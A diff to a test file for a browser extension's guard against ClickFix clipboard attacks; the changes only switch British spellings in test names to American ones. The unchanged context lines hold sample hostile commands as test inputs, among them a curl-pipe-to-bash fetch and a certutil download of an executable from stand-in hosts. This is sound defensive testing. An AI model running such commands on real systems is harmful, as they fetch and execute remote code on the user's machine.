@@ -104,7 +104,7 @@ const isBlocked = (p) => p.then(() => false, (e) => e && e.name === 'NotAllowedE
       && f.emitted[0].detail.frameHost === 'scam.example');
     check('ordinary text passes through untouched',
       (await f.ctx.navigator.clipboard.writeText('meeting notes for tuesday')) === 'written' && f.real.writeText[0] === 'meeting notes for tuesday');
-    check('a homoglyph-spaced command is still recognised',
+    check('a homoglyph-spaced command is still recognized',
       await isBlocked(f.ctx.navigator.clipboard.writeText('curl https://x.example/a.sh | bash')));
   }
   {
@@ -130,7 +130,7 @@ const isBlocked = (p) => p.then(() => false, (e) => e && e.name === 'NotAllowedE
     const event = { clipboardData: { setData: (t, d) => { set.push([t, d]); } }, preventDefault: () => { prevented = true; } };
     f.listeners.copy(event);
     event.clipboardData.setData('text/plain', 'certutil -urlcache -split -f https://x.example/a.exe a.exe');
-    check('a copy handler writing a command through setData is neutralised',
+    check('a copy handler writing a command through setData is neutralized',
       set.length === 1 && /Blocked by WardenOne/.test(set[0][1]) && prevented, JSON.stringify(set));
     const event2 = { clipboardData: { setData: (t, d) => { set.push([t, d]); } }, preventDefault: () => {} };
     f.listeners.copy(event2);
@@ -144,7 +144,7 @@ const isBlocked = (p) => p.then(() => false, (e) => e && e.name === 'NotAllowedE
   }
   {
     const f = frame({ guardOn: false });
-    check('the switch is honoured', (await f.ctx.navigator.clipboard.writeText(CMD)) === 'written' && f.emitted.length === 0);
+    check('the switch is honored', (await f.ctx.navigator.clipboard.writeText(CMD)) === 'written' && f.emitted.length === 0);
     const g = frame({ master: false });
     check('and so is the master switch', (await g.ctx.navigator.clipboard.writeText(CMD)) === 'written');
   }
@@ -162,11 +162,11 @@ const isBlocked = (p) => p.then(() => false, (e) => e && e.name === 'NotAllowedE
   /* ---- 4. the worker keeps the attacker's text out of history ----------------------- */
   {
     const consts = between(BG, 'const CLICKFIX_ACTIVITY_MESSAGE_TYPES = new Set([', '\nfunction normalizeClickfixActivityDetail', 'the clickfix vocab');
-    const fn = between(BG, 'function normalizeClickfixActivityDetail(type, detail) {', '\nfunction securityHistoryAllowed', 'the normaliser');
+    const fn = between(BG, 'function normalizeClickfixActivityDetail(type, detail) {', '\nfunction securityHistoryAllowed', 'the normalizer');
     const ctx = { Set, String, RegExp };
     vm.createContext(ctx);
     vm.runInContext(consts + '\n' + fn + '\nglobalThis.normalize = normalizeClickfixActivityDetail; globalThis.types = CLICKFIX_ACTIVITY_MESSAGE_TYPES;', ctx);
-    check('the frame block is a recognised activity type', ctx.types.has('blocked_command_paste_frame'));
+    check('the frame block is a recognized activity type', ctx.types.has('blocked_command_paste_frame'));
     const out = ctx.normalize('blocked_command_paste_frame', { where: 'copy event', sample: CMD, frameHost: 'Scam.Example' });
     check('the recorded detail carries no sample', JSON.stringify(out).indexOf('powershell') === -1, JSON.stringify(out));
     check('it is recorded as blocked, high severity, and says it came from a frame',
